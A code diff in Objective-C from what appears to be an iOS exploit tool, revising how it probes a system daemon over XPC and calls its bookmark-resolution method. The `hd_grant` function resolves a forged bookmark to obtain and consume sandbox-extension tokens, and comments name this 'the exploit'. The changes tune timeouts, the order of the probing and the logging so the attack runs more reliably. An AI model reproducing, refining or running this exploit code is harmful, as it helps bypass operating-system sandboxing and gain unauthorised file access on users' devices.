@@ -440,10 +440,6 @@ static NSString *HDRawXPCState(NSString *name) {
     HDXPCSetHandlerFn setHandler = HD_SYMBOL(HDXPCSetHandlerFn, "xpc_connection_set_event_handler");
     HDXPCResumeFn resume = HD_SYMBOL(HDXPCResumeFn, "xpc_connection_resume");
     HDXPCCancelFn cancel = HD_SYMBOL(HDXPCCancelFn, "xpc_connection_cancel");
-    HDXPCSendFn send = HD_SYMBOL(HDXPCSendFn, "xpc_connection_send_message_with_reply");
-    HDXPCDictCreateFn dictionaryCreate = HD_SYMBOL(HDXPCDictCreateFn, "xpc_dictionary_create");
-    HDXPCDictSetStringFn dictionarySetString =
-        HD_SYMBOL(HDXPCDictSetStringFn, "xpc_dictionary_set_string");
     typedef pid_t (*HDPidFn)(xpc_connection_t);
     HDPidFn pidOf = HD_SYMBOL(HDPidFn, "xpc_connection_get_pid");
     if (!create || !setHandler || !resume) return @"symbol-missing";
@@ -464,27 +460,16 @@ static NSString *HDRawXPCState(NSString *name) {
     });
     resume(connection);
 
-    // Phase 1: give launchd a moment without sending anything.
+    // Nothing is ever sent: the daemon hands the connection to nothing if the
+    // job did not start, and an empty dictionary is exactly the kind of message
+    // that makes a live peer close the connection on its own. Two pid samples,
+    // 0.4 s apart, are enough to tell "no process" from "process, then dropped".
     dispatch_semaphore_wait(semaphore,
-                            dispatch_time(DISPATCH_TIME_NOW, (int64_t)(0.5 * NSEC_PER_SEC)));
+                            dispatch_time(DISPATCH_TIME_NOW, (int64_t)(0.4 * NSEC_PER_SEC)));
     pid_t pid = pidOf ? pidOf(connection) : -1;
-
-    // Phase 2: no peer yet — a job started on demand needs a message.
-    if (pid <= 0 && send && dictionaryCreate) {
-        xpc_object_t message = dictionaryCreate(NULL, NULL, 0);
-        if (message && dictionarySetString) dictionarySetString(message, "probe", "drift");
-        if (message) {
-            send(connection, message,
-                 dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0),
-                 ^(xpc_object_t reply) {
-                     if (reply == XPC_ERROR_CONNECTION_INVALID) state = @"reply-invalid";
-                     else if (xpc_get_type(reply) == XPC_TYPE_ERROR) state = @"reply-error";
-                     else state = @"reply";
-                     dispatch_semaphore_signal(semaphore);
-                 });
-            dispatch_semaphore_wait(semaphore,
-                                    dispatch_time(DISPATCH_TIME_NOW, (int64_t)(1.2 * NSEC_PER_SEC)));
-        }
+    if (pid <= 0) {
+        dispatch_semaphore_wait(semaphore,
+                                dispatch_time(DISPATCH_TIME_NOW, (int64_t)(1.2 * NSEC_PER_SEC)));
         if (pidOf) pid = pidOf(connection);
     }
     if (cancel) cancel(connection);
@@ -543,24 +528,24 @@ NSDictionary<NSString *, id> *hd_reachability(void) {
 
 NSDictionary<NSString *, id> *hd_probe(void) {
     NSDate *startDate = [NSDate date];
-    NSDictionary<NSString *, id> *reachability = hd_reachability();
     NSMutableArray<NSString *> *trace = [NSMutableArray array];
 
-    // The probe resolves a bookmark of this app's own Documents: harmless (the
-    // app can already read it), always buildable, and it exercises the exact
-    // method the exploit needs. Deliberately no control call in front of it —
-    // `getVoiceShortcutsWithCompletion:` is not guaranteed to be in the daemon's
-    // interface on every build, and a method the interface cannot encode is one
-    // more way to lose the connection before the real question is asked.
+    // The real attempt comes first, with nothing in front of it. An earlier
+    // version ran a raw XPC reachability probe before this — a connection with
+    // no NSXPC session behind it, plus a message the daemon never asked for —
+    // and that is a plausible way to leave launchd's on-demand job worse off
+    // than we found it. WCLab never touches the service except through
+    // `resolveBookmarkData:`, and this now matches it.
+    //
+    // Target: a bookmark of this app's own Documents. Harmless (the app can
+    // already read it), always buildable, and it exercises the exact method the
+    // exploit needs.
     NSArray<NSString *> *documents =
         NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
     NSString *target = documents.firstObject ?: NSTemporaryDirectory();
     NSString *bookmarkFailure = nil;
     NSData *bookmark = HDBookmarkFor(target, &bookmarkFailure);
 
-    // What the first attempt used. The ladder rotates `gStrategyIndex` and
-    // rewrites `gReplyArity` as it goes, so the *final* values describe the last
-    // recipe tried, not the one the log reader is asking about.
     const NSInteger startStrategy = gStrategyIndex;
     const NSInteger startArity = gReplyArity;
 
@@ -569,8 +554,11 @@ NSDictionary<NSString *, id> *hd_probe(void) {
     NSString *resolveError = bookmarkFailure;
     BOOL ok = NO;
     if (bookmark.length) {
+        // WCLab's numbers: a first attempt may wait 5 s for a daemon that is
+        // still starting, and the whole ladder gets a generous budget because
+        // the expensive case is waiting, not failing.
         ok = HDResolveWithStrategy(bookmark, &resolvedPath, &scope, &resolveError,
-                                   2.0, 15.0, trace);
+                                   5.0, 25.0, trace);
     }
 
     NSString *tokenClass = @"none";
@@ -580,8 +568,12 @@ NSDictionary<NSString *, id> *hd_probe(void) {
         handle = HDConsumeToken(scope);
         if (handle > 0) hd_release(handle);
     }
-
     BOOL passed = ok && scope.length > 0;
+
+    // Only now, and only for the report: what launchd says about the name. It
+    // is read after the attempt so it cannot colour the attempt.
+    NSDictionary<NSString *, id> *reachability = passed ? @{} : hd_reachability();
+
     NSMutableDictionary *out = [@{
         @"ok": @(passed),
         @"stage": passed ? @"done" : @"connect",
@@ -599,7 +591,7 @@ NSDictionary<NSString *, id> *hd_probe(void) {
         out[@"error"] = resolveError ?: @"握手没有通过";
     }
     L(@"probe: %@（strategy %ld，arity %ld）", passed ? @"通过" : @"失败",
-      (long)gStrategyIndex, (long)gReplyArity);
+      (long)startStrategy, (long)startArity);
     return out;
 }
 
@@ -1241,7 +1233,7 @@ NSDictionary<NSString *, id> *hd_grant(NSString *path) {
     NSData *scope = nil;
     NSString *resolveError = nil;
     BOOL resolved = HDResolveWithStrategy(forged, &resolvedPath, &scope, &resolveError,
-                                          2.0, 15.0, nil);
+                                          5.0, 25.0, nil);
     L(@"resolveBookmarkData → url=%@ scope=%lu 字节%@", resolvedPath ?: @"nil",
       (unsigned long)scope.length,
       resolveError.length ? [@" 错误=" stringByAppendingString:resolveError] : @"");
